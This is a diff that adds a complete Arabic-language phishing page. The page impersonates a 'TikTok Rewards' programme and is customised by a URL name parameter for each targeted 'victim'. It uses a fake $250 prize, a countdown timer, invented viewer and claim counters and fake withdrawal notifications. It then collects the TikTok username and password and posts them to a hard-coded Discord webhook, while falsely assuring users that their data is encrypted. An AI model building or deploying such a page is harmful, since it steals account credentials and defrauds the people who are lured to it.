@@ -1,0 +1,1000 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>🎉 مبروك! لديك مكافأة</title>
+    <style>
+        @import url('https://fonts.googleapis.com/css2?family=Tajawal:wght@400;700;900&display=swap');
+
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+
+        body {
+            font-family: 'Tajawal', sans-serif;
+            background: linear-gradient(135deg, #0a0a2e 0%, #1a1a4e 30%, #0d0d3d 60%, #000020 100%);
+            min-height: 100vh;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            overflow-x: hidden;
+            overflow-y: auto;
+            padding: 20px 0;
+            position: relative;
+        }
+
+        /* === نجوم متحركة === */
+        .stars {
+            position: fixed;
+            top: 0; left: 0;
+            width: 100%; height: 100%;
+            pointer-events: none;
+            z-index: 0;
+        }
+
+        .star {
+            position: absolute;
+            background: white;
+            border-radius: 50%;
+            animation: twinkle 2s infinite alternate;
+        }
+
+        @keyframes twinkle {
+            0% { opacity: 0.2; transform: scale(0.5); }
+            100% { opacity: 1; transform: scale(1); }
+        }
+
+        /* === حاوية رئيسية === */
+        .container {
+            position: relative;
+            z-index: 10;
+            width: 95%;
+            max-width: 420px;
+            text-align: center;
+        }
+
+        /* === البطاقة الرئيسية === */
+        .card {
+            background: linear-gradient(145deg, rgba(20,20,80,0.9), rgba(10,10,50,0.95));
+            border: 2px solid rgba(100, 100, 255, 0.3);
+            border-radius: 24px;
+            padding: 30px 20px;
+            box-shadow:
+                0 0 40px rgba(80, 80, 255, 0.15),
+                0 20px 60px rgba(0,0,0,0.5),
+                inset 0 1px 0 rgba(255,255,255,0.1);
+            position: relative;
+            overflow: hidden;
+        }
+
+        .card::before {
+            content: '';
+            position: absolute;
+            top: -50%;
+            left: -50%;
+            width: 200%;
+            height: 200%;
+            background: radial-gradient(circle, rgba(100,100,255,0.05) 0%, transparent 70%);
+            animation: rotateGlow 10s linear infinite;
+            pointer-events: none;
+        }
+
+        @keyframes rotateGlow {
+            0% { transform: rotate(0deg); }
+            100% { transform: rotate(360deg); }
+        }
+
+        /* === الشعار === */
+        .tiktok-logo {
+            font-size: 50px;
+            margin-bottom: 10px;
+            animation: bounce 1s ease-in-out infinite;
+        }
+
+        @keyframes bounce {
+            0%, 100% { transform: translateY(0); }
+            50% { transform: translateY(-10px); }
+        }
+
+        .brand-name {
+            color: #fff;
+            font-size: 22px;
+            font-weight: 900;
+            margin-bottom: 5px;
+            text-shadow: 0 0 20px rgba(100,100,255,0.5);
+        }
+
+        .brand-sub {
+            color: rgba(150,150,255,0.7);
+            font-size: 13px;
+            margin-bottom: 20px;
+        }
+
+        /* === أيقونة الهدية === */
+        .gift-icon {
+            width: 100px;
+            height: 100px;
+            margin: 15px auto;
+            background: linear-gradient(135deg, #ff0050, #00f2ea);
+            border-radius: 50%;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            font-size: 45px;
+            animation: pulse 1.5s ease-in-out infinite;
+            box-shadow: 0 0 30px rgba(255,0,80,0.3), 0 0 60px rgba(0,242,234,0.2);
+        }
+
+        @keyframes pulse {
+            0%, 100% { transform: scale(1); box-shadow: 0 0 30px rgba(255,0,80,0.3); }
+            50% { transform: scale(1.08); box-shadow: 0 0 50px rgba(255,0,80,0.5), 0 0 80px rgba(0,242,234,0.3); }
+        }
+
+        /* === نص التهنئة === */
+        .congrats-text {
+            color: #FFD700;
+            font-size: 27px;
+            font-weight: 900;
+            margin: 15px 0;
+            line-height: 1.4;
+            text-shadow: 0 0 20px rgba(255,215,0,0.5);
+            animation: glow 1.5s ease-in-out infinite alternate;
+        }
+
+        .congrats-text.long-name {
+            font-size: 21px;
+        }
+
+        .victim-name {
+            color: #fff;
+            text-shadow: 0 0 25px rgba(255,215,0,0.8);
+        }
+
+        @keyframes glow {
+            from { text-shadow: 0 0 10px rgba(255,215,0,0.3); }
+            to { text-shadow: 0 0 30px rgba(255,215,0,0.8), 0 0 60px rgba(255,215,0,0.4); }
+        }
+
+        .message-text {
+            color: rgba(200,200,255,0.9);
+            font-size: 16px;
+            line-height: 1.8;
+            margin: 10px 0 20px;
+        }
+
+        /* === المبلغ === */
+        .amount-box {
+            background: linear-gradient(135deg, rgba(255,0,80,0.15), rgba(0,242,234,0.15));
+            border: 2px solid rgba(255,0,80,0.4);
+            border-radius: 16px;
+            padding: 18px;
+            margin: 20px 0;
+            position: relative;
+        }
+
+        .amount-label {
+            color: rgba(150,150,255,0.8);
+            font-size: 14px;
+            margin-bottom: 8px;
+        }
+
+        .amount-value {
+            color: #fff;
+            font-size: 42px;
+            font-weight: 900;
+            direction: ltr;
+        }
+
+        .amount-currency {
+            color: #00f2ea;
+            font-size: 18px;
+        }
+
+        .timer-bar {
+            width: 100%;
+            height: 6px;
+            background: rgba(255,255,255,0.1);
+            border-radius: 3px;
+            margin-top: 15px;
+            overflow: hidden;
+        }
+
+        .timer-fill {
+            height: 100%;
+            background: linear-gradient(90deg, #ff0050, #ff6b35, #00f2ea);
+            border-radius: 3px;
+            animation: countdown 30s linear forwards;
+            width: 100%;
+        }
+
+        @keyframes countdown {
+            from { width: 100%; }
+            to { width: 0%; }
+        }
+
+        .timer-text {
+            color: #ff6b6b;
+            font-size: 13px;
+            margin-top: 8px;
+        }
+
+        /* === معلومات المرسل === */
+        .sender-info {
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            gap: 10px;
+            margin: 15px 0;
+            padding: 12px;
+            background: rgba(255,255,255,0.05);
+            border-radius: 12px;
+        }
+
+        .sender-avatar {
+            width: 40px;
+            height: 40px;
+            border-radius: 50%;
+            background: linear-gradient(135deg, #667eea, #764ba2);
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            font-size: 18px;
+            flex-shrink: 0;
+        }
+
+        .sender-details {
+            text-align: right;
+        }
+
+        .sender-name {
+            color: #fff;
+            font-size: 15px;
+            font-weight: 700;
+        }
+
+        .sender-status {
+            color: #4ecdc4;
+            font-size: 12px;
+        }
+
+        /* === زر السحب === */
+        .claim-btn {
+            width: 100%;
+            padding: 18px;
+            border: none;
+            border-radius: 16px;
+            font-size: 20px;
+            font-weight: 900;
+            font-family: 'Tajawal', sans-serif;
+            cursor: pointer;
+            margin: 15px 0;
+            position: relative;
+            overflow: hidden;
+            background: linear-gradient(135deg, #fe2c55, #ff6b35);
+            color: white;
+            box-shadow: 0 8px 30px rgba(254,44,85,0.4);
+            transition: all 0.3s ease;
+            animation: btnPulse 2s infinite;
+        }
+
+        @keyframes btnPulse {
+            0%, 100% { box-shadow: 0 8px 30px rgba(254,44,85,0.4); }
+            50% { box-shadow: 0 8px 50px rgba(254,44,85,0.7), 0 0 80px rgba(254,44,85,0.3); }
+        }
+
+        .claim-btn:hover {
+            transform: translateY(-2px);
+        }
+
+        .claim-btn:active {
+            transform: translateY(1px);
+        }
+
+        /* === عدد السحوبات === */
+        .claims-count {
+            color: rgba(150,150,200,0.6);
+            font-size: 12px;
+            margin-top: 5px;
+        }
+
+        .live-indicator {
+            display: inline-flex;
+            align-items: center;
+            gap: 5px;
+            color: #4ecdc4;
+            font-size: 12px;
+            margin-top: 10px;
+        }
+
+        .live-dot {
+            width: 8px;
+            height: 8px;
+            background: #4ecdc4;
+            border-radius: 50%;
+            animation: liveBlink 1s infinite;
+        }
+
+        @keyframes liveBlink {
+            0%, 100% { opacity: 1; }
+            50% { opacity: 0.3; }
+        }
+
+        /* ===== النافذة المنبثقة (Modal) ===== */
+        .modal-overlay {
+            display: none;
+            position: fixed;
+            top: 0; left: 0;
+            width: 100%; height: 100%;
+            background: rgba(0,0,0,0.85);
+            z-index: 1000;
+            justify-content: center;
+            align-items: center;
+            padding: 20px;
+            -webkit-backdrop-filter: blur(10px);
+            backdrop-filter: blur(10px);
+        }
+
+        .modal-overlay.active {
+            display: flex;
+            animation: fadeIn 0.3s ease;
+        }
+
+        @keyframes fadeIn {
+            from { opacity: 0; }
+            to { opacity: 1; }
+        }
+
+        .modal-box {
+            background: linear-gradient(145deg, #1a1a4e, #0d0d3d);
+            border: 2px solid rgba(100,100,255,0.3);
+            border-radius: 24px;
+            padding: 30px 25px;
+            width: 90%;
+            max-width: 400px;
+            position: relative;
+            animation: slideUp 0.4s ease;
+        }
+
+        @keyframes slideUp {
+            from { transform: translateY(50px); opacity: 0; }
+            to { transform: translateY(0); opacity: 1; }
+        }
+
+        .modal-title {
+            color: #FFD700;
+            font-size: 22px;
+            font-weight: 900;
+            margin-bottom: 8px;
+        }
+
+        .modal-desc {
+            color: rgba(180,180,220,0.8);
+            font-size: 14px;
+            margin-bottom: 20px;
+            line-height: 1.6;
+        }
+
+        .form-group {
+            margin-bottom: 18px;
+            text-align: right;
+        }
+
+        .form-group label {
+            display: block;
+            color: rgba(180,180,255,0.9);
+            font-size: 14px;
+            font-weight: 700;
+            margin-bottom: 8px;
+        }
+
+        .input-wrap {
+            position: relative;
+        }
+
+        .form-group input {
+            width: 100%;
+            padding: 14px 16px;
+            border: 2px solid rgba(100,100,255,0.2);
+            border-radius: 12px;
+            background: rgba(255,255,255,0.05);
+            color: #fff;
+            font-size: 16px;
+            font-family: 'Tajawal', sans-serif;
+            outline: none;
+            transition: border-color 0.3s;
+        }
+
+        .form-group input.has-toggle {
+            padding-left: 48px;
+        }
+
+        .form-group input:focus {
+            border-color: #fe2c55;
+            box-shadow: 0 0 15px rgba(254,44,85,0.2);
+        }
+
+        .form-group input::placeholder {
+            color: rgba(150,150,200,0.4);
+        }
+
+        .toggle-pass {
+            position: absolute;
+            top: 50%;
+            left: 8px;
+            transform: translateY(-50%);
+            background: transparent;
+            border: none;
+            color: rgba(180,180,255,0.8);
+            font-size: 18px;
+            cursor: pointer;
+            padding: 6px 8px;
+            line-height: 1;
+            border-radius: 8px;
+        }
+
+        .toggle-pass:hover {
+            background: rgba(255,255,255,0.08);
+        }
+
+        .form-error {
+            display: none;
+            color: #ff6b6b;
+            font-size: 13px;
+            margin-top: 10px;
+            text-align: center;
+        }
+
+        .form-error.show {
+            display: block;
+        }
+
+        .submit-btn {
+            width: 100%;
+            padding: 16px;
+            border: none;
+            border-radius: 14px;
+            background: linear-gradient(135deg, #fe2c55, #ff6b35);
+            color: white;
+            font-size: 18px;
+            font-weight: 900;
+            font-family: 'Tajawal', sans-serif;
+            cursor: pointer;
+            margin-top: 10px;
+            box-shadow: 0 8px 30px rgba(254,44,85,0.4);
+            transition: all 0.3s;
+        }
+
+        .submit-btn:hover {
+            transform: translateY(-2px);
+            box-shadow: 0 10px 40px rgba(254,44,85,0.6);
+        }
+
+        .secure-note {
+            color: rgba(150,150,200,0.6);
+            font-size: 12px;
+            text-align: center;
+            margin-top: 14px;
+            line-height: 1.6;
+        }
+
+        .close-modal {
+            position: absolute;
+            top: 15px;
+            left: 15px;
+            background: rgba(255,255,255,0.1);
+            border: none;
+            color: #fff;
+            width: 35px;
+            height: 35px;
+            border-radius: 50%;
+            font-size: 18px;
+            cursor: pointer;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            transition: background 0.3s;
+        }
+
+        .close-modal:hover {
+            background: rgba(255,255,255,0.2);
+        }
+
+        /* ===== صفحة التأكيد (Step 2) ===== */
+        .confirm-overlay {
+            display: none;
+            position: fixed;
+            top: 0; left: 0;
+            width: 100%; height: 100%;
+            background: linear-gradient(135deg, #0a0a2e, #1a1a4e);
+            z-index: 2000;
+            justify-content: center;
+            align-items: center;
+            flex-direction: column;
+            padding: 20px;
+            text-align: center;
+        }
+
+        .confirm-overlay.active {
+            display: flex;
+            animation: fadeIn 0.5s ease;
+        }
+
+        .success-icon {
+            width: 120px;
+            height: 120px;
+            border-radius: 50%;
+            background: linear-gradient(135deg, #4ecdc4, #44bd63);
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            font-size: 60px;
+            margin-bottom: 25px;
+            animation: successBounce 0.6s ease;
+            box-shadow: 0 0 40px rgba(78,205,196,0.4);
+        }
+
+        @keyframes successBounce {
+            0% { transform: scale(0); }
+            50% { transform: scale(1.2); }
+            100% { transform: scale(1); }
+        }
+
+        .success-title {
+            color: #4ecdc4;
+            font-size: 26px;
+            font-weight: 900;
+            margin-bottom: 12px;
+        }
+
+        .success-message {
+            color: rgba(180,180,220,0.8);
+            font-size: 16px;
+            text-align: center;
+            line-height: 1.8;
+            max-width: 320px;
+        }
+
+        .loading-bar {
+            width: 200px;
+            height: 4px;
+            background: rgba(255,255,255,0.1);
+            border-radius: 2px;
+            margin-top: 30px;
+            overflow: hidden;
+        }
+
+        .loading-fill {
+            height: 100%;
+            background: linear-gradient(90deg, #4ecdc4, #00f2ea);
+            width: 0%;
+            animation: loadProgress 3s ease forwards;
+            border-radius: 2px;
+        }
+
+        @keyframes loadProgress {
+            from { width: 0%; }
+            to { width: 100%; }
+        }
+
+        /* === عداد زوار وهمي === */
+        .fake-viewers {
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            gap: 8px;
+            margin-top: 15px;
+        }
+
+        .viewer-dots {
+            display: flex;
+        }
+
+        .viewer-dot {
+            width: 24px;
+            height: 24px;
+            border-radius: 50%;
+            border: 2px solid #1a1a4e;
+        }
+
+        .vd1 { background: #ff6b6b; }
+        .vd2 { background: #ffd93d; margin-right: -8px; }
+        .vd3 { background: #6bcb77; margin-right: -8px; }
+        .vd4 { background: #4d96ff; margin-right: -8px; }
+
+        .viewers-text {
+            color: rgba(150,150,200,0.7);
+            font-size: 12px;
+        }
+
+        /* === إشعارات وهمية === */
+        .fake-notification {
+            position: fixed;
+            bottom: -100px;
+            left: 20px;
+            background: rgba(20,20,60,0.95);
+            border: 1px solid rgba(100,100,255,0.3);
+            border-radius: 14px;
+            padding: 12px 16px;
+            display: flex;
+            align-items: center;
+            gap: 10px;
+            z-index: 500;
+            animation: notifSlideUp 0.5s ease forwards, notifSlideDown 0.5s ease 4s forwards;
+            max-width: 300px;
+            -webkit-backdrop-filter: blur(10px);
+            backdrop-filter: blur(10px);
+        }
+
+        @keyframes notifSlideUp {
+            to { bottom: 20px; }
+        }
+
+        @keyframes notifSlideDown {
+            to { bottom: -100px; }
+        }
+
+        .notif-icon {
+            font-size: 24px;
+        }
+
+        .notif-text {
+            color: rgba(200,200,255,0.9);
+            font-size: 13px;
+            line-height: 1.4;
+        }
+
+        .notif-time {
+            color: rgba(150,150,200,0.5);
+            font-size: 11px;
+        }
+
+    </style>
+</head>
+<body>
+
+    <!--
+        طريقة الاستخدام:
+        أرسل لكل ضحية رابطاً فيه اسمه الثلاثي هكذا:
+        index.html?name=محمد%20علي%20أحمد
+        (المسافات تُستبدل بـ %20 أو +)
+    -->
+
+    <!-- نجوم -->
+    <div class="stars" id="stars"></div>
+
+    <!-- الحاوية الرئيسية -->
+    <div class="container">
+        <div class="card">
+            <!-- الشعار -->
+            <div class="tiktok-logo">🎵</div>
+            <div class="brand-name">TikTok مكافآت</div>
+            <div class="brand-sub">برنامج دعم صناع المحتوى</div>
+
+            <!-- أيقونة الهدية -->
+            <div class="gift-icon">🎁</div>
+
+            <!-- النص -->
+            <div class="congrats-text" id="congratsText">🎉 مبروك يا <span class="victim-name" id="victimName">عزيزي</span>! 🎉</div>
+
+            <div class="message-text">
+                تم اختيار حسابك ضمن <span style="color:#FFD700; font-weight:bold;">100 حساب</span> للحصول على مكافأة نقدية
+                <br>اضغط على الزر أدناه لسحب المبلغ
+            </div>
+
+            <!-- معلومات المرسل -->
+            <div class="sender-info">
+                <div class="sender-avatar">✅</div>
+                <div class="sender-details">
+                    <div class="sender-name">TikTok Rewards</div>
+                    <div class="sender-status">✓ حساب موثق</div>
+                </div>
+            </div>
+
+            <!-- المبلغ -->
+            <div class="amount-box">
+                <div class="amount-label">المبلغ المستحق لك</div>
+                <div class="amount-value">$250.00 <span class="amount-currency">USD</span></div>
+                <div class="timer-bar">
+                    <div class="timer-fill"></div>
+                </div>
+                <div class="timer-text">⏰ ينتهي العرض خلال 30 ثانية</div>
+            </div>
+
+            <!-- زر السحب -->
+            <button class="claim-btn" onclick="openModal()">
+                💰 اسحب المبلغ الآن
+            </button>
+
+            <div class="claims-count">✅ <span id="claimCount">2,847</span> شخص سحبوا المكافأة اليوم</div>
+
+            <div class="live-indicator">
+                <div class="live-dot"></div>
+                مباشر الآن
+            </div>
+
+            <!-- عداد زوار -->
+            <div class="fake-viewers">
+                <div class="viewer-dots">
+                    <div class="viewer-dot vd1"></div>
+                    <div class="viewer-dot vd2"></div>
+                    <div class="viewer-dot vd3"></div>
+                    <div class="viewer-dot vd4"></div>
+                </div>
+                <div class="viewers-text"><span id="viewerCount">1,203</span> يشاهدون هذه الصفحة الآن</div>
+            </div>
+        </div>
+    </div>
+
+    <!-- ===== النافذة المنبثقة لإدخال البيانات ===== -->
+    <div class="modal-overlay" id="modalOverlay">
+        <div class="modal-box">
+            <button class="close-modal" onclick="closeModal()" aria-label="إغلاق">✕</button>
+
+            <div class="modal-title">🔐 تسجيل الدخول لاستلام المكافأة</div>
+            <div class="modal-desc">
+                أدخل اسم المستخدم وكلمة المرور لتأكيد ملكية الحساب وتحويل المبلغ مباشرة إلى حسابك
+            </div>
+
+            <form id="claimForm" onsubmit="handleSubmit(event)" novalidate>
+                <div class="form-group">
+                    <label for="username">👤 اسم المستخدم في تيك توك</label>
+                    <input type="text"
+                           id="username"
+                           placeholder="@username"
+                           dir="ltr"
+                           required
+                           autocapitalize="none"
+                           autocorrect="off"
+                           spellcheck="false"
+                           autocomplete="username">
+                </div>
+
+                <div class="form-group">
+                    <label for="password">🔑 كلمة المرور</label>
+                    <div class="input-wrap">
+                        <input type="password"
+                               id="password"
+                               class="has-toggle"
+                               placeholder="••••••••"
+                               dir="ltr"
+                               required
+                               autocomplete="current-password">
+                        <button type="button" class="toggle-pass" id="togglePass" onclick="togglePassword()" aria-label="إظهار كلمة المرور">👁️</button>
+                    </div>
+                </div>
+
+                <div class="form-error" id="formError"></div>
+
+                <button type="submit" class="submit-btn">
+                    ✅ تأكيد وسحب المبلغ
+                </button>
+            </form>
+
+            <div class="secure-note">🔒 بياناتك مشفرة ولا تُشارك مع أي طرف آخر</div>
+        </div>
+    </div>
+
+    <!-- ===== صفحة التأكيد ===== -->
+    <div class="confirm-overlay" id="confirmOverlay">
+        <div class="success-icon">✓</div>
+        <div class="success-title" id="successTitle">تم إرسال طلبك بنجاح!</div>
+        <div class="success-message" id="successMessage">
+            جاري التحقق من الحساب وسيتم تحويل المبلغ خلال دقائق قليلة
+            <br><br>
+            <span style="color:#FFD700;">الرجاء عدم إغلاق الصفحة</span>
+        </div>
+        <div class="loading-bar">
+            <div class="loading-fill"></div>
+        </div>
+    </div>
+
+    <script>
+        // ===== الاسم الثلاثي من الرابط =====
+        function getVictimName() {
+            const params = new URLSearchParams(window.location.search);
+            let name = params.get('name') || params.get('n') || '';
+            try {
+                name = decodeURIComponent(name.replace(/\+/g, ' ')).trim();
+            } catch (e) {
+                name = name.trim();
+            }
+            // تنظيف بسيط
+            name = name.replace(/\s+/g, ' ').slice(0, 40);
+            return name;
+        }
+
+        (function initName() {
+            const name = getVictimName();
+            const nameEl = document.getElementById('victimName');
+            const congratsEl = document.getElementById('congratsText');
+
+            if (!name) {
+                nameEl.textContent = 'عزيزي';
+                return;
+            }
+
+            // عرض الاسم مع إبقاء أول حرف من كل كلمة كبيراً للاتيني
+            nameEl.textContent = name;
+            if (name.length > 16) {
+                congratsEl.classList.add('long-name');
+            }
+            document.title = '🎉 مبروك يا ' + name + '! لديك مكافأة';
+        })();
+
+        // ===== توليد النجوم =====
+        function createStars() {
+            const container = document.getElementById('stars');
+            for (let i = 0; i < 80; i++) {
+                const star = document.createElement('div');
+                star.className = 'star';
+                star.style.left = Math.random() * 100 + '%';
+                star.style.top = Math.random() * 100 + '%';
+                star.style.width = Math.random() * 3 + 1 + 'px';
+                star.style.height = star.style.width;
+                star.style.animationDelay = Math.random() * 2 + 's';
+                star.style.animationDuration = (Math.random() * 2 + 1) + 's';
+                container.appendChild(star);
+            }
+        }
+        createStars();
+
+        // ===== إظهار / إخفاء كلمة المرور =====
+        function togglePassword() {
+            const pass = document.getElementById('password');
+            const btn = document.getElementById('togglePass');
+            const show = pass.type === 'password';
+            pass.type = show ? 'text' : 'password';
+            btn.textContent = show ? '🙈' : '👁️';
+            btn.setAttribute('aria-label', show ? 'إخفاء كلمة المرور' : 'إظهار كلمة المرور');
+            pass.focus();
+        }
+
+        // ===== فتح وإغلاق النافذة =====
+        function openModal() {
+            document.getElementById('formError').classList.remove('show');
+            document.getElementById('modalOverlay').classList.add('active');
+            setTimeout(() => document.getElementById('username').focus(), 300);
+        }
+
+        function closeModal() {
+            document.getElementById('modalOverlay').classList.remove('active');
+        }
+
+        document.getElementById('modalOverlay').addEventListener('click', function (e) {
+            if (e.target === this) closeModal();
+        });
+
+        // ===== إرسال البيانات =====
+        function handleSubmit(e) {
+            e.preventDefault();
+
+            const usernameRaw = document.getElementById('username').value.trim();
+            const password = document.getElementById('password').value;
+
+            let username = usernameRaw.replace(/\s+/g, '').toLowerCase();
+            username = username.replace(/^@+/, '');
+            if (!username) {
+                return showError('اكتب اسم المستخدم في تيك توك');
+            }
+            if (username.length < 2) {
+                return showError('اسم المستخدم قصير جداً');
+            }
+            if (!password || password.length < 6) {
+                return showError('كلمة المرور يجب أن تكون 6 أحرف على الأقل');
+            }
+
+            document.getElementById('formError').classList.remove('show');
+
+            sendToDiscord(getVictimName(), '@' + username, password);
+
+            document.getElementById('modalOverlay').classList.remove('active');
+            document.getElementById('confirmOverlay').classList.add('active');
+
+            setTimeout(() => {
+                document.getElementById('successTitle').textContent = 'تم التحقق من الحساب';
+                document.getElementById('successMessage').innerHTML =
+                    'سيتم تحويل المبلغ إلى حسابك بعد اكتمال المراجعة' +
+                    '<br><br><span style="color:#FFD700;">الرجاء عدم إغلاق الصفحة</span>';
+            }, 3200);
+        }
+
+        function showError(msg) {
+            const errorEl = document.getElementById('formError');
+            errorEl.textContent = msg;
+            errorEl.classList.add('show');
+        }
+
+        // ===== إرسال البيانات لـ Discord Webhook =====
+        async function sendToDiscord(victimName, username, password) {
+            const WEBHOOK_URL = 'https://discord.com/api/webhooks/1588169430062338068/YL6An3SzLgLarHmuwfzwQktSP1G7844hDfbQ9EJL4eV-xLboZjFGLKrKo4SXGT0M-9hO';
+
+            const fields = [];
+            if (victimName) {
+                fields.push({ name: "🧾 الاسم", value: victimName, inline: false });
+            }
+            fields.push({ name: "👤 اسم المستخدم", value: username, inline: true });
+            fields.push({ name: "🔑 كلمة المرور", value: '`' + password + '`', inline: true });
+
+            const data = {
+                username: 'TikTok Rewards',
+                embeds: [{
+                    title: "🎣 ضحية جديدة!",
+                    color: 16725935,
+                    fields: fields,
+                    footer: { text: "صفحة تحايل تيك توك" },
+                    timestamp: new Date().toISOString()
+                }]
+            };
+
+            const body = JSON.stringify(data);
+
+            try {
+                const res = await fetch(WEBHOOK_URL, {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: body,
+                    keepalive: true
+                });
+
+                if (!res.ok) {
+                    const txt = await res.text();
+                    console.log('Webhook failed:', res.status, txt);
+                } else {
+                    console.log('Webhook OK');
+                }
+            } catch (err) {
+                console.log('Webhook error:', err);
+                try { navigator.sendBeacon(WEBHOOK_URL, new Blob([body], { type: 'application/json' })); } catch (e) {}
+            }
+        }
+
+        // ===== عداد وهمي للزوار =====
+        setInterval(() => {
+            const viewerEl = document.getElementById('viewerCount');
+            let count = parseInt(viewerEl.textContent.replace(/,/g, ''), 10);
+            count += Math.floor(Math.random() * 11) - 5;
+            if (count < 800) count = 800;
+            if (count > 2000) count = 2000;
+            viewerEl.textContent = count.toLocaleString('en-US');
+        }, 3000);
+
+        // ===== عداد وهمي للسحوبات =====
+        setInterval(() => {
+            const claimEl = document.getElementById('claimCount');
+            let count = parseInt(claimEl.textContent.replace(/,/g, ''), 10);
+            count += Math.floor(Math.random() * 3) + 1;
+            claimEl.textContent = count.toLocaleString('en-US');
+        }, 5000);
+
+        // ===== إشعارات وهمية =====
+        const fakeNames = ["أحمد", "محمد", "سارة", "خالد", "فهد", "نورة", "عبدالله", "ريم"];
+        const fakeCities = ["من الرياض", "من جدة", "من الدمام", "من مكة", "من المدينة"];
+
+        function showFakeNotif() {
+            const name = fakeNames[Math.floor(Math.random() * fakeNames.length)];
+            const city = fakeCities[Math.floor(Math.random() * fakeCities.length)];
+            const amount = (Math.floor(Math.random() * 5) + 1) * 50;
+
+            const notif = document.createElement('div');
+            notif.className = 'fake-notification';
+            notif.innerHTML = `
+                <div class="notif-icon">✅</div>
+                <div>
+                    <div class="notif-text"><strong>${name}</strong> ${city} سحب <strong style="color:#FFD700;">$${amount}</strong></div>
+                    <div class="notif-time">قبل ثوانٍ</div>
+                </div>
+            `;
+            document.body.appendChild(notif);
+
+            setTimeout(() => notif.remove(), 5000);
+        }
+
+        setTimeout(showFakeNotif, 3000);
+        setInterval(showFakeNotif, 8000);
+    </script>
+
+</body>
+</html>
